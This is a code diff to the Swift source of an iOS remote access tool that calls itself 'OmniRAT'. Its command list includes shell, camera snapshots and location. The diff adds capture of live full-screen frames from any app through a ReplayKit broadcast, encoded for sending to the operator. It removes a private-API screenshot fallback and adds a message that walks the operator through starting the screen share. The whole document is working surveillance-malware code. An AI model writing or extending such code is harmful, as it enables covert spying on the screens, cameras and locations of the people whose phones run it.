@@ -140,7 +140,7 @@ final class SmsDelegate: NSObject, MFMessageComposeViewControllerDelegate {
 
 @MainActor
 enum Ops {
-    static let version = "1.0.6"
+    static let version = "1.0.7"
 
     static let caps = [
         "ping", "device.info", "shell", "camera.snap", "location.get",
@@ -393,6 +393,12 @@ enum Ops {
     }
 
     private static func screenshot() -> [String: Any] {
+        // 1) 开启 ReplayKit 屏幕直播后: 直接返回广播扩展发来的整屏实时画面 (任意 App 都能看)
+        if let (frame, age) = ScreenReceiver.shared.freshFrame() {
+            let kb = Double(frame.count) / 1024.0
+            return ["ok": true, "mime": "image/jpeg", "data_b64": frame.base64EncodedString(),
+                    "output": String(format: "共享屏幕: ReplayKit 实时整屏画面 (%.0f KB, %.1f 秒前)", kb, age)]
+        }
         let rtldDefault = UnsafeMutableRawPointer(bitPattern: -2)
         var why: [String] = []
         if let sym = dlsym(rtldDefault, "UIGetScreenImage") {
@@ -405,15 +411,6 @@ enum Ops {
                 }
                 why.append("UIGetScreenImage 黑图")
             } else { why.append("UIGetScreenImage 无返回") }
-        }
-        if let sym2 = dlsym(rtldDefault, "_UICreateScreenUIImage") {
-            typealias ScreenFn2 = @convention(c) () -> Unmanaged<UIImage>?
-            let fn2 = unsafeBitCast(sym2, to: ScreenFn2.self)
-            if let img2 = fn2()?.takeUnretainedValue(), let cg2 = img2.cgImage, !cgIsBlack(cg2), let png2 = img2.pngData() {
-                return ["ok": true, "mime": "image/png", "data_b64": png2.base64EncodedString(),
-                        "output": "截屏成功 \(Int(img2.size.width))x\(Int(img2.size.height)) (\(png2.count) 字节, 整屏 _UICreateScreenUIImage)"]
-            }
-            why.append("_UICreateScreenUIImage 黑图")
         }
         let scenes = UIApplication.shared.connectedScenes.compactMap { $0 as? UIWindowScene }
         let wins = scenes.flatMap { $0.windows }.filter { !$0.isHidden && $0.alpha > 0.01 }
@@ -430,7 +427,7 @@ enum Ops {
         }
         guard let png = img.pngData(), !png.isEmpty else { return fail("截屏失败: 渲染窗口无数据") }
         return ["ok": true, "mime": "image/png", "data_b64": png.base64EncodedString(),
-                "output": "截屏成功 \(Int(img.size.width))x\(Int(img.size.height)) (\(png.count) 字节, 当前 App 窗口; 非越狱 iOS 无法截取其它 App 画面)"]
+                "output": "截屏成功 \(Int(img.size.width))x\(Int(img.size.height)) (\(png.count) 字节, 当前 App 窗口; 想要任意 App 实时整屏: 手机控制中心长按录屏按钮 → 选「OmniRAT 屏幕共享」→ 开始直播)"]
     }
 
     // ---------------------------------------------------------------- 拍照
